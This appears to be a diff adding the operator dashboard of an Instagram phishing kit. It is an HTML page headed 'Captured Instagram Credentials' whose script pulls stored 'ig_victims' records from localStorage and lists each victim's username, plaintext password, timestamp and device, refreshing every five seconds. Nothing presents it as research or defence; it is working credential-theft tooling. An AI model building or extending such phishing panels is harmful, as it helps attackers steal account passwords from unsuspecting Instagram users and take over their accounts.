@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Admin Panel · Captured Credentials</title>
+  <style>
+    body {
+      background: #0b0e14;
+      color: #e0e7ef;
+      font-family: 'Courier New', monospace;
+      padding: 24px;
+    }
+    h1 {
+      color: #ef4444;
+      border-bottom: 2px solid #334155;
+      padding-bottom: 12px;
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      background: #1a1f2b;
+      border-radius: 12px;
+      overflow: hidden;
+      margin-top: 20px;
+    }
+    th {
+      background: #ef4444;
+      color: white;
+      padding: 12px;
+      text-align: left;
+    }
+    td {
+      padding: 12px;
+      border-bottom: 1px solid #2a3745;
+    }
+    button {
+      background: #ef4444;
+      color: white;
+      border: none;
+      padding: 10px 20px;
+      border-radius: 30px;
+      font-weight: bold;
+      cursor: pointer;
+      margin: 10px 5px;
+    }
+    .empty {
+      text-align: center;
+      padding: 40px;
+      color: #6b7a8f;
+    }
+  </style>
+</head>
+<body>
+  <h1>🕵️ Captured Instagram Credentials</h1>
+  <div style="margin-bottom:20px;">
+    <button onclick="loadData()">🔄 Refresh</button>
+    <button onclick="clearData()">🗑️ Clear All</button>
+    <span style="margin-left:20px;">Total: <span id="victimCount">0</span></span>
+  </div>
+  <div id="tableContainer"></div>
+
+  <script>
+    function loadData() {
+      const data = localStorage.getItem('ig_victims');
+      const container = document.getElementById('tableContainer');
+      if (!data) {
+        container.innerHTML = '<div class="empty">No credentials captured yet.</div>';
+        document.getElementById('victimCount').textContent = '0';
+        return;
+      }
+      const victims = JSON.parse(data);
+      document.getElementById('victimCount').textContent = victims.length;
+      
+      let html = '<table><thead><tr><th>#</th><th>Username</th><th>Password</th><th>Timestamp</th><th>Device</th></tr></thead><tbody>';
+      victims.reverse().forEach((v, i) => {
+        html += `<tr>
+          <td>${victims.length - i}</td>
+          <td>${v.username}</td>
+          <td>${v.password}</td>
+          <td>${v.timestamp}</td>
+          <td style="font-size:12px; max-width:200px; overflow:hidden; text-overflow:ellipsis;">${v.userAgent}</td>
+        </tr>`;
+      });
+      html += '</tbody></table>';
+      container.innerHTML = html;
+    }
+    
+    function clearData() {
+      if (confirm('Delete all captured data?')) {
+        localStorage.removeItem('ig_victims');
+        loadData();
+      }
+    }
+    
+    loadData();
+    setInterval(loadData, 5000);
+  </script>
+</body>
+</html>
